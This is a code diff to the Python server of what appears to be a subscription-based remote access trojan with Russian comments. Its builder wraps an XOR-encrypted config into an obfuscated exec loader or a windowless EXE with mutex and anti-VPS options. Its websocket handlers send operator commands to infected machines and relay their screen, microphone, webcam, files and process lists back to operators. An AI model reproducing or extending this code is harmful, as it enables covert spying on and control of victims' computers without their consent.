@@ -37,7 +37,7 @@ try:
             db = firestore.client()
         else:
             raise Exception("Firebase key not found")
-except Exception as e: 
+except Exception as e:
     print(f"CRITICAL ERROR: Firebase init failed - {e}")
     raise SystemExit(1)
 
@@ -229,13 +229,12 @@ async def upload_chunk(request: Request, client_id: str = Form(...), file_id: st
         return {"status": "ok"}
     except Exception as e: return {"error": str(e)}
 
-# ================== ОБНОВЛЕННЫЙ БИЛДЕР ==================
+# ================== БИЛДЕР ==================
 @app.post("/build_exe")
 async def build_exe(request: Request, name: str = Form("client"), mutex: str = Form("KARAR_DEFAULT"), comment: str = Form(""), stub: str = Form("python"), antivps: bool = Form(False), build_type: str = Form("py")):
     session = await validate_session(request.cookies.get("session_token"))
     if not session: return JSONResponse({"error": "Not auth"}, status_code=403)
-    
-    # Проверка подписки
+
     docs = await _to_thread(lambda: list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream()))
     if not docs: return JSONResponse({"error": "User not found"}, status_code=404)
     u = docs[0].to_dict()
@@ -246,7 +245,7 @@ async def build_exe(request: Request, name: str = Form("client"), mutex: str = F
 
     owner = session["username"]
     safe_name = "".join(c for c in name if c.isalnum() or c in "._-") or "client"
-    
+
     base_url = os.environ.get("PUBLIC_BASE", "").strip().rstrip("/")
     if not base_url: return JSONResponse({"error": "PUBLIC_BASE not configured"}, status_code=500)
     if base_url.startswith("https://"): base_url = "wss://" + base_url[len("https://"):]
@@ -260,26 +259,25 @@ async def build_exe(request: Request, name: str = Form("client"), mutex: str = F
 
     token = secrets.token_urlsafe(24)
     client_id = f"{safe_name}_{secrets.token_hex(3)}"
-    
+
     config = {"owner": owner, "server": base_url, "token": token, "client_id": client_id, "mutex": mutex, "antivps": antivps}
     key = "Nikt0Key"
     encrypted = "".join(chr(ord(ch) ^ ord(key[i % len(key)])) for i, ch in enumerate(json.dumps(config)))
     enc_b64 = base64.b64encode(encrypted.encode()).decode()
-    
+
     final_payload = payload_code.replace('CFG_B64 = "CFG_B64"', f'CFG_B64 = "{enc_b64}"').replace('CFG_KEY = "CFG_KEY"', f'CFG_KEY = "{key}"')
 
     def _reg():
         db.collection("client_tokens").document(client_id).set({"token": token, "owner": owner, "name": client_id})
     await _to_thread(_reg)
 
-    # --- ЕСЛИ PYTHON ---
     if build_type == "py" or stub == "python":
         compressed = zlib.compress(final_payload.encode())
         xor_key = secrets.token_bytes(16)
         key_b64 = base64.b64encode(xor_key).decode()
         xor_data = bytes([b ^ xor_key[i % len(xor_key)] for i, b in enumerate(compressed)])
         enc_payload = base64.b64encode(xor_data).decode()
-        
+
         loader = f"""import zlib, base64
 key = base64.b64decode("{key_b64}")
 data = base64.b64decode("{enc_payload}")
@@ -288,25 +286,19 @@ exec(zlib.decompress(raw).decode())
 """
         return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
 
-    # --- ЕСЛИ EXE ---
     elif build_type == "exe":
         try:
-            # Проверяем наличие pyinstaller
             try:
                 subprocess.run([sys.executable, "-m", "PyInstaller", "--version"], check=True, capture_output=True)
             except:
-                # Устанавливаем pyinstaller, если нет
                 subprocess.run([sys.executable, "-m", "pip", "install", "pyinstaller"], check=True, capture_output=True)
 
-            # Создаем временную папку для сборки
             temp_dir = tempfile.mkdtemp()
             script_path = os.path.join(temp_dir, "client.py")
-            
+
             with open(script_path, "w", encoding="utf-8") as f:
                 f.write(final_payload)
 
-            # Собираем EXE
-            # --noconsole (без CMD), --onefile (всё в одном), --collect-all (библиотеки)
             cmd = [
                 sys.executable, "-m", "PyInstaller",
                 "--noconfirm", "--onefile", "--noconsole",
@@ -326,7 +318,7 @@ exec(zlib.decompress(raw).decode())
                 return JSONResponse({"error": "EXE not built"}, status_code=500)
 
             return FileResponse(exe_path, media_type="application/octet-stream", headers={"Content-Disposition": f"attachment; filename={safe_name}.exe"})
-        
+
         except Exception as e:
             return JSONResponse({"error": f"Build failed: {str(e)}"}, status_code=500)
 
@@ -377,7 +369,7 @@ async def websocket_admin(websocket: WebSocket):
     await websocket.accept()
     session = await validate_session(websocket.cookies.get("session_token"))
     if not session: await websocket.close(code=4401); return
-    
+
     def _check_ban():
         docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
         if docs and docs[0].to_dict().get("banned"): return True
@@ -398,15 +390,23 @@ async def websocket_admin(websocket: WebSocket):
                 cid, cmd = msg.get("client_id"), msg.get("cmd")
                 target = clients.get(cid)
                 if target and (session.get("role") == "admin" or target.get("owner") == username):
-                    try: 
+                    try:
                         if target["ws"].client_state == WebSocketState.CONNECTED:
                             await target["ws"].send_text(json.dumps({"cmd": cmd}))
+                    except: pass
+                else:
+                    # диагностика
+                    try:
+                        await websocket.send_text(json.dumps({
+                            "type": "log", "client_id": cid,
+                            "text": f"[SERVER] команда не доставлена: target={'online' if target else 'offline'}"
+                        }))
                     except: pass
             elif msg.get("action") == "message":
                 cid, text = msg.get("client_id"), msg.get("text")
                 target = clients.get(cid)
                 if target and (session.get("role") == "admin" or target.get("owner") == username):
-                    try: 
+                    try:
                         if target["ws"].client_state == WebSocketState.CONNECTED:
                             await target["ws"].send_text(json.dumps({"type": "message", "text": text}))
                     except: pass
@@ -418,7 +418,7 @@ async def websocket_admin(websocket: WebSocket):
 async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""):
     await websocket.accept()
     key = client_id.lower()
-    
+
     def _check_owner_license():
         doc = db.collection("client_tokens").document(key).get()
         if not doc.exists: return None
@@ -434,48 +434,66 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
         return info
 
     info = await _to_thread(_check_owner_license)
-    if not info or not secrets.compare_digest(token, info.get("token", "")): 
+    if not info or not secrets.compare_digest(token, info.get("token", "")):
         await websocket.close(code=4403); return
-    
+
     clients[key] = {"ws": websocket, "owner": info.get("owner", "Unknown"), "last_seen": time.time(), "name": info.get("name", key)}
     await notify_clients()
-    
+
     try:
         while True:
             data = await websocket.receive()
             if data.get("type") == "websocket.disconnect": break
+
+            # ---------- БИНАРЬ ----------
             if "bytes" in data and data["bytes"]:
                 bin_data = data["bytes"]
-                if bin_data.startswith(b"SCREEN:"):
-                    for ws_admin, sess in list(admin_connections.items()):
-                        if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
-                            try:
-                                await ws_admin.send_text(json.dumps({"type": "screen_frame_bin", "client_id": key}))
-                                await ws_admin.send_bytes(bin_data[7:])
-                            except: pass
-                elif bin_data.startswith(b"MIC:"):
-                    for ws_admin, sess in list(admin_connections.items()):
-                        if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
-                            try:
-                                await ws_admin.send_text(json.dumps({"type": "mic_frame", "client_id": key}))
-                                await ws_admin.send_bytes(bin_data[4:])
-                            except: pass
-                elif bin_data.startswith(b"WEBCAM:"):
-                    for ws_admin, sess in list(admin_connections.items()):
-                        if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
-                            try:
-                                await ws_admin.send_text(json.dumps({"type": "webcam_frame", "client_id": key}))
-                                await ws_admin.send_bytes(bin_data[7:])
-                            except: pass
+                # форвардим as-is с префиксом SCREEN:/WEBCAM:/MIC:
+                for ws_admin, sess in list(admin_connections.items()):
+                    if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
+                        try:
+                            await ws_admin.send_bytes(bin_data)
+                        except Exception:
+                            pass
                 continue
+
             if not data.get("text"): continue
             try: msg = json.loads(data["text"])
             except: continue
+
             mtype = msg.get("type")
-            if mtype == "ping":
-                await websocket.send_text(json.dumps({"type": "pong"}))
-            elif mtype in ["log", "message", "webcam_frame", "proc_list"]:
-                await _broadcast_admin(json.dumps({"type": mtype, "client_id": key, "text": msg.get("text", ""), "data": msg.get("data", ""), "procs": msg.get("procs", [])}), info.get("owner"))
+
+            if mtype == "log":
+                await _broadcast_admin(json.dumps({
+                    "type": "log",
+                    "client_id": key,
+                    "text": msg.get("text", "")
+                }), info.get("owner"))
+
+            elif mtype == "file":
+                await _broadcast_admin(json.dumps({
+                    "type": "file",
+                    "client_id": key,
+                    "name": msg.get("name", "file.bin"),
+                    "b64": msg.get("b64", "")
+                }), info.get("owner"))
+
+            elif mtype == "proc_list":
+                await _broadcast_admin(json.dumps({
+                    "type": "proc_list",
+                    "client_id": key,
+                    "procs": msg.get("procs", [])
+                }), info.get("owner"))
+
+            elif mtype == "message":
+                await _broadcast_admin(json.dumps({
+                    "type": "message",
+                    "client_id": key,
+                    "text": msg.get("text", "")
+                }), info.get("owner"))
+
+            # ping/pong мёртвый код убран — uvicorn отвечает на control frame сам
+
     except: pass
     finally:
         cur = clients.get(key)
